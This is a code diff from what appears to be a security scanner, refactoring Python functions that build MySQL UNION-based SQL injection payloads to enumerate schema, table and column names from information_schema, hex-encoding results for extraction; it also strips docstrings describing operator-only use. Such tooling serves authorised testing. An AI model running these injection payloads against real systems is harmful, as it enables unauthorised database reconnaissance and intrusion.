@@ -404,46 +404,44 @@ def _mysql_metadata_union_value(
         prefix = selected + '" UNION ALL SELECT '
     else:
         prefix = selected + " UNION ALL SELECT "
-    values = [expression] + ["NULL"] * (union_columns - 1)
-    return prefix + ",".join(values) + "-- "
+    return prefix + ",".join([expression] + ["NULL"] * (union_columns - 1)) + "-- "
 
 
 def _mysql_metadata_value(
     observation: ScannerObservation, marker: str, submitted_value: str
 ) -> str | None:
-    """Extract only a separately rendered marker value, never a reflected query."""
     from html import unescape
     body = unescape(observation.body.decode("utf-8", errors="replace"))
-    reflected_forms = (
-        submitted_value,
-        submitted_value.replace(" ", "+"),
+    for reflected in (
+        submitted_value, submitted_value.replace(" ", "+"),
         submitted_value.replace(" ", "%20"),
-    )
-    for reflected in reflected_forms:
+    ):
         if reflected:
             body = body.replace(reflected, "")
     match = re.search(re.escape(marker) + r"([^<\r\n]{0,4096})", body, re.I)
-    if not match:
-        return None
-    return " ".join(match.group(1).split()).strip()[:4096]
+    return " ".join(match.group(1).split()).strip()[:4096] if match else None
+
+
+def _decode_mysql_hex_list(raw: str, limit: int) -> tuple[str, ...]:
+    values = []
+    for token in raw.split(",")[:limit]:
+        if not token or len(token) > 1024 or not re.fullmatch(r"(?:[0-9a-fA-F]{2})+", token):
+            continue
+        try:
+            value = bytes.fromhex(token).decode("utf-8")
+        except (ValueError, UnicodeDecodeError):
+            continue
+        if value:
+            values.append(value[:128])
+    return tuple(dict.fromkeys(values))
 
 
 def enumerate_mysql_metadata(
-    url: str,
-    parameter: str,
-    request: Callable[[str], ScannerObservation],
-    *,
-    union_columns: int,
-    database_name: str,
-    table_name: str | None = None,
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    union_columns: int, database_name: str, table_name: str | None = None,
     payload_callback: Callable[[str, str, int, int], None] | None = None,
 ) -> MySQLMetadataResult:
-    """Explicitly enumerate bounded MySQL schema/table/column metadata.
-
-    This function is separate from detection and must only be invoked by an
-    operator after SQLi verification and an explicit metadata-enumeration action.
-    It queries information_schema metadata only, never application-table rows.
-    """
+    """Explicitly enumerate bounded MySQL information_schema metadata only."""
     if not isinstance(database_name, str) or not database_name or len(database_name) > 128:
         raise ValueError("Select a valid database name before metadata enumeration.")
     if table_name is not None and (
@@ -475,40 +473,40 @@ def enumerate_mysql_metadata(
 
     database_hex = database_name.encode("utf-8").hex()
     schemas_expr = (
-        "CONCAT('SWARM_SCHEMAS:',COALESCE((SELECT GROUP_CONCAT(schema_name "
+        "CONCAT('SWARM_SCHEMAS:',COALESCE((SELECT GROUP_CONCAT(HEX(schema_name) "
         "ORDER BY schema_name SEPARATOR 0x2c) FROM (SELECT schema_name "
         "FROM information_schema.schemata ORDER BY schema_name LIMIT 50) "
         "AS swarm_schema_rows),''))"
     )
     tables_expr = (
-        "CONCAT('SWARM_TABLES:',COALESCE((SELECT GROUP_CONCAT(table_name "
+        "CONCAT('SWARM_TABLES:',COALESCE((SELECT GROUP_CONCAT(HEX(table_name) "
         "ORDER BY table_name SEPARATOR 0x2c) FROM (SELECT table_name "
         f"FROM information_schema.tables WHERE table_schema=0x{database_hex} "
         "ORDER BY table_name LIMIT 100) AS swarm_table_rows),''))"
     )
     schema_raw = run_query("schema", "SWARM_SCHEMAS:", schemas_expr, 1)
     tables_raw = run_query("table", "SWARM_TABLES:", tables_expr, 3)
-    schemas = tuple(dict.fromkeys(item.strip() for item in schema_raw.split(",") if item.strip()))[:50]
-    tables = tuple(dict.fromkeys(item.strip() for item in tables_raw.split(",") if item.strip()))[:100]
+    schemas = _decode_mysql_hex_list(schema_raw, 50)
+    tables = _decode_mysql_hex_list(tables_raw, 100)
 
     columns: tuple[tuple[str, str], ...] = ()
     if table_name is not None:
         table_hex = table_name.encode("utf-8").hex()
         columns_expr = (
             "CONCAT('SWARM_COLUMNS:',COALESCE((SELECT GROUP_CONCAT("
-            "CONCAT(column_name,0x3a,column_type) ORDER BY ordinal_position "
+            "HEX(CONCAT(column_name,0x3a,column_type)) ORDER BY ordinal_position "
             "SEPARATOR 0x2c) FROM (SELECT column_name,column_type,ordinal_position "
             "FROM information_schema.columns "
             f"WHERE table_schema=0x{database_hex} AND table_name=0x{table_hex} "
             "ORDER BY ordinal_position LIMIT 100) AS swarm_column_rows),''))"
         )
         columns_raw = run_query("column", "SWARM_COLUMNS:", columns_expr, 5)
-        parsed = []
-        for item in columns_raw.split(",")[:100]:
-            name, separator, data_type = item.partition(":")
-            if separator and name and data_type:
-                parsed.append((name[:128], data_type[:128]))
-        columns = tuple(parsed)
+        columns = tuple(
+            (name[:128], data_type[:128])
+            for item in _decode_mysql_hex_list(columns_raw, 100)
+            for name, separator, data_type in [item.partition(":")]
+            if separator and name and data_type
+        )
 
     return MySQLMetadataResult(
         database_name=database_name, schemas=schemas, tables=tables, columns=columns,
